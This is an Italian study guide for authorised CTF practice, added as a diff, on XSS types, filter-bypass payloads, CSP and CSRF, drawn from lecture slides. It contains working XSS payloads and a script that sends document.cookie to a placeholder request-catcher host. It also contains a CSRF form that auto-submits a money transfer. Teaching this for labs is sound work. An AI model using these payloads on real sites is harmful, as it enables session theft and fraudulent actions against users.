@@ -1,0 +1,135 @@
+================================================================================
+XSS, CSRF, SICUREZZA CLIENT — GUIDA APPROFONDITA CON ESEMPI
+Fonti: lezione_venerdi_assente.pdf, LezioneWebCC_040326.pdf
+================================================================================
+Solo applicazioni di esercitazione / CTF autorizzate.
+================================================================================
+
+--------------------------------------------------------------------------------
+1) XSS — TIPI
+--------------------------------------------------------------------------------
+
+Reflected: il payload è nella richiesta (URL/form) e compare nella risposta.
+Stored: il payload è salvato (DB/messaggio) e viene servito a più utenti.
+DOM-based: il sink è in JavaScript lato client (location.hash, document.write, ecc.)
+senza passare dal server (Burp vede meno — occhio al DevTools).
+
+
+--------------------------------------------------------------------------------
+2) PAYLOAD DI BASE (ESEMPI — ADATTA AL CONTESTO)
+--------------------------------------------------------------------------------
+
+  <script>alert(1)</script>
+  <img src=x onerror=alert(1)>
+  <svg onload=alert(1)>
+  <body onload=alert(1)>
+  "><script>alert(1)</script>
+  '-alert(1)-'
+
+Chiusura contesto HTML/attributo:
+  Se sei dentro un attributo value="QUI", prova:
+    " onmouseover=alert(1) x="
+    " autofocus onfocus=alert(1) x="
+
+
+--------------------------------------------------------------------------------
+3) BYPASS FILTRI COMUNI NELLE CHALLENGE XSS
+--------------------------------------------------------------------------------
+
+--- 3.1 Tag <script> bloccato ---
+
+  Event handlers su altri tag: <img>, <svg>, <details>, <marquee>, <video><source>
+
+--- 3.2 Parola "alert" o parentesi () filtrate ---
+
+  - Location / name callback:
+      <script>location='javascript:alert(1)'</script>   (dipende da contesto)
+  - String.fromCharCode (verbose ma utile)
+  - Template literals se consentiti
+
+--- 3.3 Case-sensitive filter ---
+
+  Mixed case tag/attributi (HTML5 spesso case-insensitive sui tag):
+      <ScRiPt>alert(1)</sCrIpT>
+      <IMG SRC=x ONERROR=alert(1)>
+
+--- 3.4 Doppio encoding / escape ---
+
+  Se il server decodifica due volte o fa escape parziale:
+      %253Cscript%253E...   (doppio encode di <)
+
+--- 3.5 Filtro su "onerror=" / "onload=" ---
+
+  Tab/newline in attributi (a volte):
+      <img src=x onerror	=alert(1)>
+  Slash finale, attributi senza virgolette (parser permissivi):
+      <img src=x onerror=alert`1`>
+
+--- 3.6 CSP (Content-Security-Policy) presente ---
+
+  Leggi header CSP in Burp:
+    - Se c'è 'unsafe-inline' → spesso ancora fattibile inline.
+    - Se c'è nonce/hash → serve vulnerabilità aggiuntiva (JSONP, gadget, ecc.).
+  In CTF a volte CSP è "parte della challenge".
+
+
+--------------------------------------------------------------------------------
+4) FURTO COOKIE / EXFIL (IDEA DA LAB — HTTP VERSO TUO ENDPOINT)
+--------------------------------------------------------------------------------
+
+Le slide citano Request Catcher: https://requestcatcher.com/
+
+Flusso tipico didattico:
+  1) Crei un sottodominio catcher che logga richieste GET.
+  2) Payload che invia document.cookie verso quel dominio (solo se cookie non
+     HttpOnly — altrimenti serve altro vettore).
+
+Esempio concettuale (NON copiare ciecamente: virgolette/escape dipendono dal sink):
+
+  <script>
+    new Image().src='https://TUO-SUBDOMAIN.requestcatcher.com/?c='+encodeURIComponent(document.cookie);
+  </script>
+
+
+--------------------------------------------------------------------------------
+5) CSRF — PATTERN DIDATTICO
+--------------------------------------------------------------------------------
+
+Se la vittima è autenticata con cookie di sessione e un form POST non ha token:
+
+  <form action="https://victim.site/transfer" method="POST" id="f">
+    <input name="to" value="attacker">
+    <input name="amount" value="9999">
+  </form>
+  <script>document.getElementById('f').submit();</script>
+
+Mitigazioni: token anti-CSRF, SameSite=Lax/Strict, verifica Origin.
+
+
+--------------------------------------------------------------------------------
+6) STRUMENTI CITATI A LEZIONE
+--------------------------------------------------------------------------------
+
+  Request Catcher — https://requestcatcher.com/
+  CyberChef — https://cyberchef.org/  (encoding, attenzione agli escape)
+  Burp Suite — proxy, repeater
+  JavaScript — documentazione MDN (in gara: niente IA se regolamento lo vieta)
+
+Lab XSS (materiale aggiuntivo citato):
+  https://xss.challenge.training.hacq.me/
+
+
+--------------------------------------------------------------------------------
+7) CHECKLIST RAPIDA IN GARA (XSS)
+--------------------------------------------------------------------------------
+
+  [ ] Dove finisce il mio input? (HTML body, attributo, script, JSON dentro JS)
+  [ ] Quale contesto devo chiudere? (virgolette, tag, template)
+  [ ] Filtri evidenti? (tag blacklist, eventi, parole chiave)
+  [ ] CSP? Leggi header.
+  [ ] Serve exfil? endpoint esterno consentito dal regolamento?
+
+
+================================================================================
+FINE GUIDA
+================================================================================
